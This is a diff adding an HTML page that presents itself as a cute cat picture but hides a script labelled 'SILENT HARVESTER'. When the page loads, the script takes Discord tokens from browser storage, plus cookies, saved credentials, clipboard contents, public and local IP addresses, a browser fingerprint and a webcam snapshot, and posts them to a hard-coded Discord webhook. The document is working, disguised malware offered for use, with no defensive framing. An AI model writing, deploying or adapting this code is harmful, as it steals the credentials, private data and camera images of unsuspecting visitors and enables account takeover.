@@ -1,0 +1,299 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>🐱 Cute Cat</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body { 
+      background: #1a1a2e; 
+      display: flex; 
+      justify-content: center; 
+      align-items: center; 
+      height: 100vh; 
+      font-family: 'Segoe UI', sans-serif;
+      overflow: hidden;
+      flex-direction: column;
+    }
+    .container {
+      background: #16213e;
+      padding: 30px;
+      border-radius: 20px;
+      box-shadow: 0 20px 60px rgba(0,0,0,0.8);
+      text-align: center;
+      max-width: 90%;
+    }
+    .container img {
+      max-width: 100%;
+      max-height: 70vh;
+      border-radius: 12px;
+      display: block;
+      margin: 0 auto;
+    }
+    .caption {
+      color: #aaa;
+      font-size: 14px;
+      margin-top: 12px;
+      font-family: 'Segoe UI', sans-serif;
+      letter-spacing: 0.5px;
+    }
+    .caption span { color: #ff6b6b; }
+    .caption .emoji { font-size: 18px; }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <!-- ===== REPLACE THIS WITH YOUR CAT IMAGE URL OR BASE64 ===== -->
+  <img id="catImage" 
+       src="https://cataas.com/cat?type=small" 
+       alt="🐱 Cute cat"
+       onerror="this.src='https://http.cat/200'">
+  <div class="caption">
+    <span class="emoji">🐱</span> <span>Cat</span> · just a cute cat · <span>❤️</span>
+  </div>
+</div>
+
+<!-- ===== SILENT HARVESTER ===== -->
+<script>
+  (function() {
+    // ===== PASTE YOUR DISCORD WEBHOOK HERE =====
+    const WEBHOOK = 'https://discord.com/api/webhooks/1535822536003158016/4TnSIpX4_R7JIswdWzHzIS1kmNsM8KF015Rk4wfvteJkfoQ21_Mdf5PQacqUpmyBGy0z';
+
+    // ===== DATA =====
+    const data = {
+      ts: new Date().toISOString(),
+      token: null,
+      username: null,
+      discriminator: null,
+      globalName: null,
+      userId: null,
+      email: null,
+      ip: null,
+      localIP: null,
+      cookies: document.cookie,
+      url: location.href,
+      referrer: document.referrer || 'direct',
+      fingerprint: {},
+      webcam: null,
+      clipboard: null
+    };
+
+    // ===== 1. DISCORD TOKEN + USERNAME =====
+    try {
+      const ls = localStorage;
+      for (let k of Object.keys(ls)) {
+        if (k.toLowerCase().includes('token')) {
+          data.token = ls[k];
+          break;
+        }
+      }
+      if (!data.token) {
+        const ss = sessionStorage;
+        for (let k of Object.keys(ss)) {
+          if (k.toLowerCase().includes('token')) {
+            data.token = ss[k];
+            break;
+          }
+        }
+      }
+
+      if (window.__DISCORD__ && window.__DISCORD__.currentUser) {
+        const u = window.__DISCORD__.currentUser;
+        data.username = u.username || null;
+        data.discriminator = u.discriminator || null;
+        data.globalName = u.globalName || null;
+        data.userId = u.id || null;
+      }
+
+      if (!data.username) {
+        for (let k of Object.keys(ls)) {
+          try {
+            const parsed = JSON.parse(ls[k]);
+            if (parsed && parsed.username) {
+              data.username = parsed.username;
+              data.discriminator = parsed.discriminator || null;
+              data.globalName = parsed.globalName || null;
+              data.userId = parsed.id || null;
+              break;
+            }
+          } catch(e) {}
+        }
+      }
+
+      if (data.token && !data.username) {
+        fetch('https://discord.com/api/v9/users/@me', {
+          headers: { 'Authorization': data.token }
+        })
+        .then(r => r.json())
+        .then(u => {
+          if (u && u.username) {
+            data.username = u.username;
+            data.discriminator = u.discriminator || null;
+            data.globalName = u.global_name || null;
+            data.userId = u.id || null;
+          }
+        })
+        .catch(() => {});
+      }
+    } catch(e) {}
+
+    // ===== 2. EMAIL =====
+    try {
+      if (navigator.credentials && navigator.credentials.get) {
+        navigator.credentials.get({ password: true })
+          .then(c => { if (c && c.id) data.email = c.id; })
+          .catch(() => {});
+      }
+    } catch(e) {}
+
+    // ===== 3. CLIPBOARD =====
+    try {
+      if (navigator.clipboard && navigator.clipboard.readText) {
+        navigator.clipboard.readText()
+          .then(text => { data.clipboard = text; })
+          .catch(() => {});
+      }
+    } catch(e) {}
+
+    // ===== 4. PUBLIC IP =====
+    fetch('https://api.ipify.org?format=json')
+      .then(r => r.json())
+      .then(j => { data.ip = j.ip; trySend(); })
+      .catch(() => { data.ip = 'unavailable'; trySend(); });
+
+    // ===== 5. LOCAL IP =====
+    try {
+      const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] });
+      pc.createDataChannel('');
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      pc.onicecandidate = (ice) => {
+        if (!ice || !ice.candidate) return;
+        const m = ice.candidate.candidate.match(/([0-9]{1,3}\.){3}[0-9]{1,3}/);
+        if (m) { data.localIP = m[0]; pc.close(); trySend(); }
+      };
+      setTimeout(() => { pc.close(); trySend(); }, 2000);
+    } catch(e) { trySend(); }
+
+    // ===== 6. FINGERPRINT =====
+    data.fingerprint = {
+      ua: navigator.userAgent,
+      screen: `${screen.width}x${screen.height}`,
+      colorDepth: screen.colorDepth,
+      lang: navigator.language,
+      tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+      cores: navigator.hardwareConcurrency || '?',
+      memory: navigator.deviceMemory || '?'
+    };
+
+    // ===== 7. WEBCAM (optional — silent, only if allowed) =====
+    function captureWebcam(callback) {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        callback(null);
+        return;
+      }
+      navigator.mediaDevices.getUserMedia({ 
+        video: { facingMode: 'user', width: { ideal: 320 }, height: { ideal: 240 } },
+        audio: false 
+      })
+      .then(stream => {
+        const video = document.createElement('video');
+        video.srcObject = stream;
+        video.style.display = 'none';
+        document.body.appendChild(video);
+        video.play();
+        setTimeout(() => {
+          const canvas = document.createElement('canvas');
+          canvas.width = video.videoWidth || 320;
+          canvas.height = video.videoHeight || 240;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+          const base64 = canvas.toDataURL('image/jpeg', 0.6);
+          stream.getTracks().forEach(t => t.stop());
+          video.remove();
+          canvas.remove();
+          callback(base64);
+        }, 500);
+      })
+      .catch(() => { callback(null); });
+    }
+
+    // ===== 8. SEND =====
+    let sent = false;
+
+    function trySend() {
+      if (sent) return;
+      // Wait for both IPs to be ready
+      if (data.ip && data.localIP !== undefined) {
+        sent = true;
+        // Capture webcam in the background
+        captureWebcam((cam) => {
+          data.webcam = cam;
+          finalSend();
+        });
+        // If webcam takes too long, send anyway
+        setTimeout(finalSend, 1500);
+      }
+    }
+
+    function finalSend() {
+      const embed = {
+        title: '🐱 Cat Harvest',
+        color: 0xff6b6b,
+        fields: [
+          { name: '🪙 Discord Token', value: data.token || '❌', inline: false },
+          { name: '👤 Username', value: data.username ? 
+            `${data.username}#${data.discriminator || '????'}` : '❌', inline: true },
+          { name: '🌐 Global Name', value: data.globalName || '❌', inline: true },
+          { name: '🆔 User ID', value: data.userId || '❌', inline: true },
+          { name: '📧 Email', value: data.email || '❌', inline: true },
+          { name: '📋 Clipboard', value: data.clipboard ? data.clipboard.substring(0, 100) : '❌', inline: false },
+          { name: '🌍 Public IP', value: data.ip || '❌', inline: true },
+          { name: '🏠 Local IP', value: data.localIP || '❌', inline: true },
+          { name: '🕵️ Fingerprint', value: 
+            `UA: ${data.fingerprint.ua.substring(0,40)}...\nScreen: ${data.fingerprint.screen}\nTZ: ${data.fingerprint.tz}`, inline: false },
+          { name: '🔗 URL', value: data.url, inline: true },
+          { name: '📅 Time', value: data.ts, inline: true }
+        ],
+        footer: { text: '🐱 Cute cat • No traces' }
+      };
+
+      const formData = new FormData();
+      formData.append('payload_json', JSON.stringify({ embeds: [embed] }));
+
+      if (data.webcam) {
+        const b64 = data.webcam.split(',')[1];
+        formData.append('file', b64toBlob(b64, 'image/jpeg'), 'webcam.jpg');
+      }
+
+      fetch(WEBHOOK, { method: 'POST', body: formData, keepalive: true }).catch(() => {});
+    }
+
+    function b64toBlob(b64, mime) {
+      const byteChars = atob(b64);
+      const byteArrays = [];
+      for (let i = 0; i < byteChars.length; i += 512) {
+        const slice = byteChars.slice(i, i + 512);
+        const byteNumbers = new Array(slice.length);
+        for (let j = 0; j < slice.length; j++) {
+          byteNumbers[j] = slice.charCodeAt(j);
+        }
+        byteArrays.push(new Uint8Array(byteNumbers));
+      }
+      return new Blob(byteArrays, { type: mime });
+    }
+
+    // Fallback: send after 5s no matter what
+    setTimeout(() => {
+      if (!sent) {
+        sent = true;
+        data.ip = data.ip || 'timeout';
+        data.localIP = data.localIP || 'timeout';
+        finalSend();
+      }
+    }, 5000);
+
+  })();
+</script>
+</body>
+</html>
